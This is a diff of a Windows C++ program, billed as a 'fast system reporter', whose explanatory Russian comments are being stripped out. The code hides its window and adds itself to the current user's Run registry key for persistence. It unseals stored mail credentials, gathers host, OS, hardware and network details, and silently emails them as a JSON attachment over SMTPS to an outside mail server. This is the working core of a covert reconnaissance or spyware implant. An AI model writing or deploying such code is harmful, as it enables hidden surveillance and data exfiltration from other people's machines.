@@ -1,22 +1,15 @@
-﻿// rev_fast_mime_gui_autorun.cpp — быстрый системный репорт → email (text + JSON-вложение),
-// без консольного окна и с автозапуском (HKCU\...\Run).
-//
-// Требуется: sealed_secrets.h с DPAPI-блобами EMAIL_BLOB, PASS_BLOB, ENTROPY (+ *_LEN).
-// Библиотеки линковки: libcurl, Ws2_32, Iphlpapi, Crypt32, Advapi32.
-// Сборка: cl /std:c++17 /EHsc /O2 rev_fast_mime_gui_autorun.cpp /link /SUBSYSTEM:WINDOWS libcurl.lib Ws2_32.lib Iphlpapi.lib Crypt32.lib Advapi32.lib
 
 #define NOMINMAX
 #define WIN32_LEAN_AND_MEAN
 
 
-// Winsock2 ДО windows.h
 #include <winsock2.h>
 #include <ws2tcpip.h>
 
 #include <windows.h>
 #include <iphlpapi.h>
 #include <wincrypt.h>
-#include <lmcons.h>     // UNLEN для GetUserNameW
+#include <lmcons.h> 
 #include <curl/curl.h>
 #define CURL_STATICLIB
 #include <cstdint>
@@ -34,7 +27,7 @@
 #pragma comment(lib, "Advapi32.lib")
 #pragma comment(linker, "/SUBSYSTEM:WINDOWS") // без консольного окна
 
-// ---------- Мини-лог (тихий режим): %TEMP%\fast_mail.log ----------
+
 static void append_log(const char* msg) {
     wchar_t tpath[MAX_PATH]; DWORD n = GetTempPathW(MAX_PATH, tpath);
     if (n == 0 || n > MAX_PATH) return;
@@ -84,7 +77,7 @@ struct Json {
     std::string str() const { return ss.str(); }
 };
 
-// ---------- Base64 c переносами 76 кол. (RFC 2045) ----------
+
 static std::string base64_encode(const uint8_t* data, size_t len) {
     static const char* T = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
     std::string out; out.reserve(((len + 2) / 3) * 4 + (len / 57) * 2);
@@ -116,7 +109,7 @@ static bool dpapi_unprotect(const unsigned char* blob, unsigned int blob_len,
     LocalFree(plain.pbData); return true;
 }
 
-// ---------- Быстрые сборщики ----------
+
 static bool reg_read_string(HKEY root, const std::wstring& sub, const std::wstring& val, std::wstring& out) {
     HKEY h = nullptr; if (RegOpenKeyExW(root, sub.c_str(), 0, KEY_READ | KEY_WOW64_64KEY, &h) != ERROR_SUCCESS) return false;
     DWORD type = 0, size = 0;
@@ -208,20 +201,20 @@ static std::string cpu_arch_name(WORD a) { switch (a) { case PROCESSOR_ARCHITECT
                                                                                              collect_host(j); collect_os(j); collect_cpu(j); collect_memory(j); collect_system_drive(j); collect_network(j); collect_power_uptime_timezone(j); j.end_obj(); return j.str();
                                                                                          }
 
-                                                                                         // ---------- Автозапуск: HKCU\Software\Microsoft\Windows\CurrentVersion\Run ----------
+
                                                                                          static bool ensure_autorun_current_user(const wchar_t* appName) {
      
                                                                                              wchar_t pathW[MAX_PATH]; DWORD n = GetModuleFileNameW(nullptr, pathW, MAX_PATH);
                                                                                              if (n == 0 || n >= MAX_PATH) { append_log("GetModuleFileNameW failed"); return false; }
 
-                                                                                             std::wstring quoted = quote_path(pathW); // "C:\path\app.exe"
+                                                                                             std::wstring quoted = quote_path(pathW);
                                                                                              HKEY hKey = nullptr;
                                                                                              LONG r = RegCreateKeyExW(HKEY_CURRENT_USER,
                                                                                                  L"Software\\Microsoft\\Windows\\CurrentVersion\\Run",
                                                                                                  0, nullptr, 0, KEY_READ | KEY_SET_VALUE, nullptr, &hKey, nullptr);
                                                                                              if (r != ERROR_SUCCESS) { append_log("RegCreateKeyExW HKCU Run failed"); return false; }
 
-                                                                                             // Проверим, совпадает ли уже установленное значение
+
                                                                                              wchar_t exist[1024]; DWORD type = REG_SZ, cb = sizeof(exist);
                                                                                              bool needSet = true;
                                                                                              if (RegGetValueW(hKey, nullptr, appName, RRF_RT_REG_SZ, &type, exist, &cb) == ERROR_SUCCESS) {
@@ -245,32 +238,32 @@ static std::string cpu_arch_name(WORD a) { switch (a) { case PROCESSOR_ARCHITECT
                                                                                              const size_t n = (msg->size() < want) ? msg->size() : want; memcpy(ptr, msg->data(), n); msg->erase(0, n); return n;
                                                                                          }
 
-                                                                                         // ---------- Точка входа (Windows subsystem, без консоли) ----------
+
                                                                                          int APIENTRY wWinMain(HINSTANCE, HINSTANCE, LPWSTR, int) {
-                                                                                             // 1) Winsock
+
                                                                                              WSADATA wsa{}; if (WSAStartup(MAKEWORD(2, 2), &wsa) != 0) { append_log("WSAStartup failed"); return 10; }
 
-                                                                                             // 2) Автозапуск (HKCU)
+
                                                                                              if (!ensure_autorun_current_user(L"FastSystemReporter")) {
                                                                                                  append_log("ensure_autorun_current_user failed");
-                                                                                                 // продолжаем работу, автозапуск не критичен для отправки письма
+
                                                                                              }
 
-                                                                                             // 3) Расшифровка учётных данных
+
                                                                                              std::string email, password;
                                                                                              if (!dpapi_unprotect(EMAIL_BLOB, EMAIL_BLOB_LEN, ENTROPY, ENTROPY_LEN, email)) { append_log("Decrypt email failed"); WSACleanup(); return 1; }
                                                                                              if (!dpapi_unprotect(PASS_BLOB, PASS_BLOB_LEN, ENTROPY, ENTROPY_LEN, password)) { append_log("Decrypt password failed"); WSACleanup(); return 2; }
 
-                                                                                             // 4) JSON + base64 для вложения
+
                                                                                              std::string json = build_snapshot_json();
                                                                                              std::string json_b64 = base64_encode(reinterpret_cast<const uint8_t*>(json.data()), json.size());
 
-                                                                                             // 5) Тема/Host
+
                                                                                              wchar_t comp[MAX_COMPUTERNAME_LENGTH + 1]{}; DWORD csz = MAX_COMPUTERNAME_LENGTH + 1;
                                                                                              std::string host = GetComputerNameExW(ComputerNamePhysicalDnsHostname, comp, &csz) ? wide_to_utf8(comp) : "host";
                                                                                              std::ostringstream subj; subj << "Fast system snapshot (" << host << ")";
 
-                                                                                             // 6) MIME сообщение (text + вложение JSON)
+
                                                                                              const char* B = "====BOUNDARY_FAST_SNAPSHOT_6f1d6b9e====";
                                                                                              std::ostringstream oss;
                                                                                              oss << "Date: " << rfc2822_date_gmt() << "\r\n";
@@ -279,14 +272,14 @@ static std::string cpu_arch_name(WORD a) { switch (a) { case PROCESSOR_ARCHITECT
                                                                                              oss << "Subject: " << subj.str() << "\r\n";
                                                                                              oss << "MIME-Version: 1.0\r\n";
                                                                                              oss << "Content-Type: multipart/mixed; boundary=\"" << B << "\"\r\n\r\n";
-                                                                                             // text/plain
+
                                                                                              oss << "--" << B << "\r\n";
                                                                                              oss << "Content-Type: text/plain; charset=utf-8\r\n";
                                                                                              oss << "Content-Transfer-Encoding: 8bit\r\n\r\n";
                                                                                              oss << "Fast system snapshot is attached as fast_system_info.json.\r\n";
                                                                                              oss << "Host: " << host << "\r\n";
                                                                                              oss << "UTC:  " << iso_utc_now() << "\r\n\r\n";
-                                                                                             // attachment
+           
                                                                                              oss << "--" << B << "\r\n";
                                                                                              oss << "Content-Type: application/json; name=\"fast_system_info.json\"\r\n";
                                                                                              oss << "Content-Transfer-Encoding: base64\r\n";
@@ -295,7 +288,7 @@ static std::string cpu_arch_name(WORD a) { switch (a) { case PROCESSOR_ARCHITECT
                                                                                              oss << "--" << B << "--\r\n";
                                                                                              std::string message = oss.str();
 
-                                                                                             // 7) Отправка SMTPS через ukr.net
+           
                                                                                              curl_global_init(CURL_GLOBAL_DEFAULT);
                                                                                              CURL* curl = curl_easy_init();
                                                                                              if (!curl) { append_log("curl init failed"); curl_global_cleanup(); secure_wipe_string(password); WSACleanup(); return 3; }
@@ -321,3 +314,4 @@ static std::string cpu_arch_name(WORD a) { switch (a) { case PROCESSOR_ARCHITECT
                                                                                              curl_slist_free_all(rcpt); curl_easy_cleanup(curl); curl_global_cleanup();
                                                                                              secure_wipe_string(password); WSACleanup(); return 0;
                                                                                          }
+
